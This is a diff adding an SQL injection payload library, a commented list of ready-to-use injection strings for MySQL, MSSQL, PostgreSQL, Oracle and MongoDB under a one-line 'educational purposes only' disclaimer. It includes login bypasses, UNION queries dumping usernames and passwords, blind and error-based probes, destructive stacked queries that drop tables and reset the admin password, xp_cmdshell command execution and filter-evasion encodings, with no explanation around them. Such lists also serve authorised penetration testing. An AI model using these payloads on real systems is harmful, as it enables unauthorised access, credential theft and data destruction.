@@ -1,0 +1,100 @@
+# SQL Injection Payloads Library
+# For educational purposes only - Use only on systems you own or have permission to test
+
+# Basic Authentication Bypass
+' OR '1'='1
+' OR '1'='1' --
+' OR '1'='1' /*
+admin' --
+admin' #
+' OR 1=1--
+' OR 1=1#
+' OR 1=1/*
+
+# Union-Based SQL Injection
+' UNION SELECT null--
+' UNION SELECT null,null--
+' UNION SELECT null,null,null--
+' UNION SELECT 1,2,3--
+' UNION SELECT username,password FROM users--
+' AND 1=2 UNION SELECT null,null--
+
+# Boolean-Based Blind SQL Injection
+' AND 1=1--
+' AND 1=2--
+' AND '1'='1
+' AND '1'='2
+1' AND '1'='1
+1' AND '1'='2
+
+# Time-Based Blind SQL Injection
+' OR SLEEP(5)--
+'; WAITFOR DELAY '00:00:05'--
+1' AND SLEEP(5)--
+1' AND SLEEP(5)#
+'; SELECT SLEEP(5)--
+' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--
+
+# Error-Based SQL Injection
+' AND EXTRACTVALUE(rand(),CONCAT(0x3a,version()))--
+' AND UPDATEXML(rand(),CONCAT(0x3a,version()),null)--
+' AND (SELECT * FROM (SELECT COUNT(*),CONCAT(version(),FLOOR(rand(0)*2))x FROM information_schema.tables GROUP BY x)a)--
+
+# Stacked Queries
+'; INSERT INTO users VALUES ('hacker','password')--
+'; DROP TABLE users--
+'; UPDATE users SET password='hacked' WHERE username='admin'--
+
+# Second-Order SQL Injection
+admin' AND (SELECT SUBSTRING(@@version,1,1))='5'--
+admin' AND (SELECT SUBSTRING(@@version,1,1))='4'--
+
+# NoSQL Injection (MongoDB)
+{"$ne": null}
+{"$gt": ""}
+{"$regex": ".*"}
+
+# PostgreSQL Specific
+' AND 1::int=1--
+' AND 1::text=1--
+'; SELECT pg_sleep(5)--
+
+# MySQL Specific
+' AND 1=1#
+' AND 1=2#
+'; SELECT SLEEP(5)#
+
+# MSSQL Specific
+'; EXEC xp_cmdshell('dir')--
+'; EXEC sp_configure 'show advanced options', 1--
+'; WAITFOR DELAY '00:00:05'--
+
+# Oracle Specific
+' AND 1=1 AND 'abc'='abc
+' AND 1=2 AND 'abc'='abc
+'; SELECT * FROM all_tables--
+
+# Bypass Filters
+'/**/OR/**/1=1--
+'/**/UNION/**/SELECT/**/null--
+'/**/AND/**/SLEEP(5)--
+'%00' OR '1'='1
+'%0A' OR '1'='1
+'%0D' OR '1'='1
+
+# Encoding Variations
+%27%20OR%20%271%27%3D%271
+%27%20UNION%20SELECT%20null--
+%27%20AND%20SLEEP%285%29--
+
+# Comments
+' OR '1'='1' --
+' OR '1'='1' /*
+' OR '1'='1' #
+' OR '1'='1' /**/
+
+# Advanced Techniques
+' AND (SELECT SUBSTRING(@@version,1,1))='5'--
+' AND (SELECT * FROM (SELECT COUNT(*),CONCAT(version(),FLOOR(rand(0)*2))x FROM information_schema.tables GROUP BY x)a)--
+' AND EXTRACTVALUE(rand(),CONCAT(0x3a,version()))--
+
